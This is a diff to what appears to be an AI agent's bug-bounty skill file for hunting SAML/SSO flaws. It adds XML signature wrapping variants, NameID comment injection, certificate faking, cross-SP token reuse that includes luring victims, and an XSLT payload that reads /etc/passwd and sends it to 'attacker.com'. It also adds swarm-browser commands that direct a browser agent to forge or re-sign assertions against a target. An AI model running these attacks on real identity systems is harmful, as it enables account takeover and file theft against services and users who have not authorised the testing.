@@ -1,6 +1,7 @@
 ---
 name: hunt-saml
-description: "Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW1-XSW8) — modify Assertion while keeping Signature valid by relocating signed element, comment injection in NameID (admin@target.com<!--evil-->@attacker.com → some parsers see admin@target.com), signature stripping (remove Signature element entirely, server should reject but doesn't), key confusion (signed by attacker's IdP, accepted by SP), audience-restriction not validated, replay attack (same Assertion accepted twice within validity window). Tools: SAML Raider Burp extension, samlmagic, manual XML manipulation. Detection: any /saml endpoint, /Shibboleth.sso, /sso/saml/, Microsoft ADFS endpoints. Validate: account takeover via altered NameID, admin role injection via altered AttributeStatement. Real paid examples on Auth0, Okta, Microsoft, custom SAML implementations. Use when hunting SSO flows, when SAML AssertionConsumerService is reachable, when chaining IdP-trust to SP-impersonation."
+sources: github
+description: "Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW1-XSW8) — modify Assertion while keeping Signature valid by relocating signed element, comment injection in NameID (admin@target.com<!--evil-->@attacker.com → some parsers see admin@target.com), signature stripping (remove Signature element entirely, server should reject but doesn't), certificate faking (self-sign and re-sign), token recipient confusion (reuse token across SPs sharing same IdP), XSLT transformation (runs before sig validation), XXE in assertion, NameID manipulation, key confusion (signed by attacker's IdP, accepted by SP), audience-restriction not validated, replay attack (same Assertion accepted twice within validity window). Tools: SAML Raider Burp extension, samlmagic, manual XML manipulation. Detection: any /saml endpoint, /Shibboleth.sso, /sso/saml/, Microsoft ADFS endpoints. Validate: account takeover via altered NameID, admin role injection via altered AttributeStatement. Real paid examples on Auth0, Okta, Microsoft, custom SAML implementations. Use when hunting SSO flows, when SAML AssertionConsumerService is reachable, when chaining IdP-trust to SP-impersonation."
 ---
 
 ## 20. SAML / SSO ATTACKS
@@ -11,6 +12,15 @@ description: "Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW1-XS
 # Find SAML endpoints
 cat $RECON_BASE/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|sp"
 # Key endpoints: /saml/acs (assertion consumer service), /sso/saml, /auth/saml/callback
+
+# Google dorks for SAML surfaces
+inurl:"/saml2?SAMLRequest="
+inurl:"/simplesaml/module.php/core/loginuserpass.php?AuthState="
+inurl:"simplesaml/saml2/idp"
+
+# Burp search to find b64 SAML in traffic
+#  PHNhbWx -> base64decode -> '<saml'
+#  PD94bWw -> base64decode -> '<?xml'
 ```
 
 ### Attack 1: XML Signature Wrapping (XSW)
@@ -36,6 +46,20 @@ cat $RECON_BASE/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|
 </saml:Response>
 ```
 
+**XSW variants (choose the right one per target library):**
+```
+XSW #1 — clone entire Response, insert original Signature as child of cloned Response.
+          Parser validates Signature on original, but uses topmost Response element.
+XSW #2 — same as #1 but uses a detached Signature instead of enveloping.
+XSW #3 — clone Assertion (not Response), insert as first child of root Response element.
+XSW #4 — clone Assertion, original Assertion becomes child of the cloned Assertion.
+XSW #5 — cloned Assertion wraps the Signature, which in turn wraps the original Assertion.
+XSW #6 — same position as #5 but nesting arrangement differs.
+XSW #7 — clone Assertion inside an `<Extensions>` child element (bypasses OpenSAML schema validation).
+XSW #8 — use a less-restrictive XML element (not Extensions) as the wrapper.
+```
+Try all 8 via SAMLRaider's "Apply XSW" button; change the top (malicious) assertion NameID to the victim account.
+
 ### Attack 2: Comment Injection in NameID
 ```xml
 <!-- XML strips comments before passing to app -->
@@ -44,6 +68,15 @@ cat $RECON_BASE/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|
 <!-- App receives: "admin@company.com" (comment stripped) -->
 <!-- Works when signer and processor handle comments differently -->
 ```
+
+**Variant II — registration-time injection:**
+```
+1. Register a new account on the SP with NameID = "admin@company.com<!--comment-->"
+2. SP stores the NameID (with comment) in its user database
+3. Some downstream systems strip the comment when rendering/processing
+4. Your account may get admin privileges
+```
+The comment can also go at the end: `admin@company.com<!--comment-->@evil.com` — the SP sees `admin@company.com` while the signature validates over the full string.
 
 ### Attack 3: Signature Stripping
 ```
@@ -73,6 +106,57 @@ Test these NameID values:
 - ${7*7} (SSTI if NameID gets rendered in a template)
 ```
 
+### Attack 6: Certificate Faking
+```
+1. Intercept SAML Response in SAMLRaider
+2. Click "Send Certificate to SAML Raider Certs"
+3. In Certs tab, highlight the cert → "Save and Self-Sign"
+4. Back in proxy: select self-signed cert from XML Signature dropdown
+5. "Remove Signatures" → then "(Re-)Sign Message" with your cert
+6. If accepted, you can sign arbitrary assertions = full ATO
+```
+
+### Attack 7: Token Recipient Confusion
+Tests whether the SP validates the `Recipient` attribute on `<SubjectConfirmationData>`.
+```
+Prerequisites: Two SPs share the same IdP (or attacker-controlled SP + target SP)
+
+Exploit 1 — cross-SP token reuse:
+  1. Log into Legit-SP (where you have an account), capture SAML token
+  2. Submit the same token to Target-SP
+  3. If Target-SP doesn't validate the Recipient URL, you're authenticated
+
+Exploit 2 — lure victim to attacker's SP:
+  1. Set up S_bad as a federated SP with the same IdP
+  2. Lure victim (target user) to register with S_bad
+  3. Capture victim's SAML token from S_bad
+  4. Submit token to Target-SP → victim's account accessed
+```
+
+### Attack 8: XSLT Transformation in SAML
+XSLT runs BEFORE signature verification in some implementations.
+```xml
+<!-- Inject inside <ds:Transforms> in the SAML assertion -->
+<ds:Signature xmlns:ds="http://www.w3.org/2000/09/xmldsig#">
+  ...
+    <ds:Transforms>
+      <ds:Transform>
+        <xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
+          <xsl:template match="doc">
+            <xsl:variable name="file" select="unparsed-text('/etc/passwd')"/>
+            <xsl:variable name="escaped" select="encode-for-uri($file)"/>
+            <xsl:variable name="attackerUrl" select="'http://attacker.com/'"/>
+            <xsl:variable name="exploitUrl" select="concat($attackerUrl,$escaped)"/>
+            <xsl:value-of select="unparsed-text($exploitUrl)"/>
+          </xsl:template>
+        </xsl:stylesheet>
+      </ds:Transform>
+    </ds:Transforms>
+  ...
+</ds:Signature>
+```
+File-read / SSRF via XSLT — does NOT require a valid signature to succeed.
+
 ### Tools
 ```bash
 # SAMLRaider (Burp extension) — automated XSW testing
@@ -87,11 +171,14 @@ base64 -w0 saml.xml  # Re-encode
 
 ### SAML Triage
 ```
-XSW successful   = Critical (ATO any user)
-Sig stripping    = Critical (ATO any user)
-Comment injection = High (ATO admin)
-XXE in assertion = High (file read / SSRF)
-NameID manip     = Medium/High (depends on what NameID maps to)
+XSW successful        = Critical (ATO any user)
+Sig stripping         = Critical (ATO any user)
+Certificate faking    = Critical (full ATO if accepted)
+Token recipient conf  = Critical (cross-SP account access)
+Comment injection     = High (ATO admin)
+XSLT transformation   = High (file read / SSRF)
+XXE in assertion      = High (file read / SSRF)
+NameID manip          = Medium/High (depends on what NameID maps to)
 ```
 
 ---
@@ -123,6 +210,24 @@ swarm-browser \
    Modify it by removing the ds:Signature element, changing the NameID to admin@target.com, \
    and re-encode as base64. Submit the modified assertion. \
    Report if the server accepts the unsigned assertion."
+```
+
+### Test certificate faking
+```bash
+swarm-browser \
+  "Log into https://target.com/saml/acs with a valid account. \
+   Capture the SAMLResponse, extract the X.509 certificate, generate a new \
+   self-signed cert with the same Subject/Issuer, and re-sign the assertion. \
+   Submit the re-signed assertion. Report if it's accepted."
+```
+
+### Test XSLT injection
+```bash
+swarm-browser \
+  "Capture a SAMLResponse from https://target.com/saml/acs. \
+   Insert the XSLT stylesheet payload inside <ds:Transforms> (before signature \
+   verification). Submit the modified assertion. Report if the server makes an \
+   outbound request to attacker.com or leaks file contents in the response."
 ```
 
 > **Note:** The headed browser runs on `DISPLAY=:0`. For headless execution, set `DISPLAY=:99` or use Xvfb.
